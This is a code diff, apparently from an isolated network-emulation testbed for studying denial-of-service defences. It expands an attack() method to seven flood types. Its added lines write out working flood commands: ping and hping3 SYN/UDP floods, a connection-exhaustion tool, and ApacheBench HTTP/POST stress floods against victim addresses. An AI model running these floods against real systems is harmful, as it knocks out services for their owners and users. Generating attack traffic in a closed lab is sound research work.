@@ -286,14 +286,23 @@ class Fabric:
                     proc.kill()
                     proc.wait()
 
+    # os 7 tipos do SMART, realizados com ferramentas nativas (nao MHDDoS).
+    # Parametros de intensidade sao provisorios; ver docs/ATAQUES.md.
+    ATTACK_TYPES = ("ICMP", "SYN", "TCP", "UDP", "HTTP", "POST", "STRESS")
+
     def attack(self, victims, attack_type):
-        """Inicia o ataque aos servicos em `victims`. ICMP/SYN = ferramentas
-        nativas; HTTP = flood de camada 7 que satura o servidor. Rede isolada."""
+        """Inicia o ataque aos servicos em `victims` com ferramentas nativas.
+
+        Suporta os 7 tipos do SMART (ICMP, SYN, TCP, UDP, HTTP, POST, STRESS).
+        ICMP/SYN/UDP sao volumetricos (L3/L4); TCP e exaustao de conexao (modelo
+        do RE-MTD); HTTP/POST/STRESS sao floods de aplicacao (L7). Rede isolada.
+        """
         from coord_seg_sla import ROOT
-        http_tool = str(ROOT / "coord_seg_sla/net/http_flood.py")
+
+        conn_tool = str(ROOT / "coord_seg_sla/net/conn_flood.py")
         kind = attack_type.upper()
-        if kind not in ("ICMP", "SYN", "HTTP"):
-            raise ValueError("Tipos suportados: ICMP, SYN, HTTP")
+        if kind not in self.ATTACK_TYPES:
+            raise ValueError(f"Tipos suportados: {', '.join(self.ATTACK_TYPES)}")
         for group in victims:
             if group in self._floods:
                 continue
@@ -302,7 +311,19 @@ class Fabric:
                 cmd = ["ping", "-s", "1400", "-i", "0.001", "-q", vip]
             elif kind == "SYN":
                 cmd = ["hping3", "-S", "-p", "80", "-i", "u2000", "-q", vip]
-            else:
+            elif kind == "UDP":
+                cmd = ["hping3", "--udp", "-p", "80", "-d", "1400", "-i", "u1000", vip]
+            elif kind == "TCP":
+                cmd = [sys.executable, conn_tool, vip, "80", "200"]
+            elif kind == "POST":
+                body = self.instance.tmp / "post_body.dat"
+                body.parent.mkdir(parents=True, exist_ok=True)
+                body.write_text("x=" + "A" * 512)
+                cmd = ["ab", "-q", "-c", "100", "-t", "300", "-p", str(body),
+                       "-T", "application/x-www-form-urlencoded", f"http://{vip}/"]
+            elif kind == "STRESS":
+                cmd = ["ab", "-q", "-c", "200", "-t", "300", f"http://{vip}/"]
+            else:  # HTTP
                 cmd = ["ab", "-q", "-c", "100", "-t", "300", f"http://{vip}/"]
             self._floods[group] = atk.popen(
                 cmd, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL
